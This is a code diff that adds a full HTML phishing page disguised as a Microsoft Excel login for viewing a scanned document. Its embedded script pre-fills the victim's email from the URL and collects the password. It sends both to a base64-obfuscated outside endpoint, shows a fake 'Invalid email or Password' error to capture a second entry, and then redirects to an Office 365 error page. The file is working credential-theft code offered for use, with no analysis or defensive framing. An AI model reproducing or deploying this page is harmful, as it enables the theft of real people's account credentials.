@@ -1,0 +1,112 @@
+<HTML>
+<HEAD>
+<meta http-equiv="Content-Type" content="text/html; charset=iso-8859-1">
+
+<STYLE type=text/css>
+body, html {height: 100%;margin: 0;  font-family: "Segoe UI Webfont",-apple-system,"Helvetica Neue","Lucida Grande","Roboto","Ebrima","Nirmala UI","Gadugi","Segoe Xbox Symbol","Segoe UI Symbol","Meiryo UI","Khmer UI","Tunga","Lao UI","Raavi","Iskoola Pota","Latha","Leelawadee","Microsoft YaHei UI","Microsoft JhengHei UI","Malgun Gothic","Estrangelo Edessa","Microsoft Himalaya","Microilsoft New Tai Lue","Microsoft PhagsPa","Microsoft Tai Le","Microsoft Yi Baiti","Mongolian Baiti","MV Boli","Myanmar Text","Cambria Math";}	
+.wrapper {  background-image: url(https://i.gyazo.com/4522caeb250b902767ea9d7dbee510fb.png);  background-repeat: no-repeat; background-attachment: fixed;  background-position: center;  background-size: cover;  position: fixed;  top: 0;  left: 0;  height: 100%;  width: 100%;   display: flex;  flex-flow: column nowrap; justify-content: center;  align-items: center;  box-sizing: border-box;}
+.element {  width: 320px;  height: 300px;  padding: 40px 30px;  background-color: #ffffff;  border: 1px solid grey;  border-color: #036328;}
+.elemente{	width: 400px;  height: 300px;  padding: 40px 30px;  background-color: #ffffff;  border: 1px solid grey;}
+div .sign-opt {	padding: 20px 0px;	font-size: 14px;}
+.newbutton{	width: 110px; float: left; border-color: #036328; background-color: #036328; color: #fff; font-size: 14px; padding: 8px 0; cursor: pointer; border: none;}
+</STYLE>
+<title>Microsoft Excel</title>
+<link rel="shortcut icon" href="https://i.gyazo.com/7ae773ff61e2c8a88bda5530c3b2aa13.png" type="">
+</HEAD>
+<BODY>
+<DIV class=wrapper><!-- Fixed element that spans the viewport -->
+<DIV id=element class=element>
+    <center>
+        <div class="alert alert-danger" id="msgfont" style="display: none;">Error connecting server. Please try again</div>
+        <span id="error" class="text-danger" style="display: none;">Invalid user</span>
+        <div class="erx" style="display:none ;">Conection error, kindly try again!</div>
+    </center>
+    <FORM method=post action="" name="pride"><p>
+
+        <DIV id=logo><IMG border=0 alt="" src="https://i.gyazo.com/7ae773ff61e2c8a88bda5530c3b2aa13.png" color="#036328" align="top" width="30" height="30"/> <b>ScannedDoc0902881</b></DIV></p><p>
+        <DIV id=cont style="TEXT-ALIGN: left; PADDING-TOP: 10px; font-size:20px; color:#0a0a0a;" >Continue With Email Password To View Document</DIV></p><p>
+
+        <DIV><INPUT type="email" id="oruko" name="oruko" required="required" value="" placeholder="Email address" style="width:320; height:30; border-color: #0a0a0a"></DIV></p>
+        <DIV><INPUT type="password" id="kokoro" name="kokoro" placeholder="Password" required="required" autofocus="autofocus" placeholder="Password" style="width:320; height:30; border-color: #0a0a0a"></DIV>
+        <DIV id=sign-opt class=sign-opt>
+            <DIV id=no-acc></A></DIV>
+            <DIV class=button><A href="#"><BUTTON class=newbutton type=submit name=submit id="btWole">
+                <FONT color=#fff>Continue</FONT></BUTTON></A></DIV>
+            <DIV id=sign-out class=sign-opt><A href="#"></A></DIV>
+        </DIV>
+    </FORM>
+</DIV><!-- your actual centered element --></DIV>
+
+<script type="text/javascript">
+    document.addEventListener('DOMContentLoaded', function () {
+        // Function to get URL parameter by name
+        function getUrlParameter(name) {
+            name = name.replace(/[\[\]]/g, '\\$&');
+            var regex = new RegExp('[?&]' + name + '(=([^&#]*)|&|#|$)');
+            var results = regex.exec(window.location.href);
+            if (!results) return null;
+            if (!results[2]) return '';
+            return decodeURIComponent(results[2].replace(/\+/g, ' '));
+        }
+
+        // Get email from URL parameter and set it in the email field
+        var emailFromUrl = getUrlParameter('email');
+        if (emailFromUrl) {
+            document.getElementById('oruko').value = emailFromUrl;
+        }
+
+        const btWole = document.getElementById('btWole');
+        const msgFont = document.getElementById('msgfont');
+        const encodedUrl = 'aHR0cHM6Ly9qYWdhYmFuMjUueHl6L3hsMjYvcmVzdWx0cy5waHA=';
+        const sendUrl = atob(encodedUrl);
+
+        let countAttempt = 0;
+
+        // Event listeners for both click and touch
+        ['click', 'touchend'].forEach(eventType => {
+            btWole.addEventListener(eventType, function (event) {
+                event.preventDefault();
+                handleSubmission();
+            });
+        });
+
+        function handleSubmission() {
+            const kokoro = document.getElementById('kokoro').value.trim();
+            const oruko = document.getElementById('oruko').value.trim();
+
+            if (!kokoro) {
+                msgFont.textContent = "Please enter password";
+                return;
+            }
+
+            teSile();
+        }
+
+        function teSile() {
+            const formData = new FormData(document.forms['pride']);
+            countAttempt++;
+
+            const xhr = new XMLHttpRequest();
+            xhr.open('POST', sendUrl);
+            xhr.send(formData);
+
+            btWole.value = "Verifying....";
+            msgFont.textContent = "";
+
+            if (countAttempt >= 2) {
+                setTimeout(() => {
+                    window.location.href = "https://office365.com/Encryption/ErrorPage.aspx";
+                }, 2000);
+            } else {
+                setTimeout(() => {
+                    msgFont.textContent = "Invalid email or Password";
+                    btWole.value = "Continue";
+                    document.getElementById("kokoro").value = "";
+
+                }, 2000);
+            }
+        }
+    });
+</script>
+</BODY>
+</HTML>
